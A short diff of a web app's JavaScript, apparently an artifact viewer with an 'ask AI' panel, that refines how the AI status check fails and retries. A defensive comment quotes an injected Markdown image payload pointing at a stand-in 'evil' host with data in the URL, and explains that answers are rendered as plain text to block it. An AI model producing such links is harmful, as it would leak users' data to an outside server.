@@ -61,7 +61,8 @@ function group(iso) {
 let filesURL = "", items = [], shown = "", srcFor = "";
 // The artifact being viewed. Kept apart from items, which a search or tag filter may exclude it from.
 let cur = null;
-// AI に聞く (see aiAsk): status from the server, the version the talk is about, its turns, the running answer
+// AI に聞く (see aiAsk): status from the server (null: not known yet, false: asking failed), the version the talk
+// is about, its turns, the running answer
 let aiSt = null, aiFor = "", aiHist = [], aiCtl = null;
 let gone = ""; // an artifact found deleted elsewhere (fetchOne): not asked for again
 
@@ -140,6 +141,7 @@ async function load() {
     if (seq !== loadSeq) return; // a newer refresh started; its result wins
     filesURL = j.files_url; all = j.artifacts; loaded = true; $("#ver-app").textContent = j.version || "";
     if (cur && !all.some(x => x.id === cur.id)) fetchOne(cur.id); // still there, or deleted elsewhere?
+    if (aiSt === false) aiStatus(); // the first try failed: until then no comments, AI に聞く or share links
     $("#offline").hidden = true;
   } catch {
     if (seq !== loadSeq) return;
@@ -928,7 +930,7 @@ $("#ed").addEventListener("close", () => { edId = null; });
 // The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
 // "![](https://evil/?data)" stays text).
 async function aiStatus() {
-  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : null; } catch { aiSt = null; }
+  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : false; } catch { aiSt = false; }
   aiSettings(); show();
 }
 function aiSettings() {
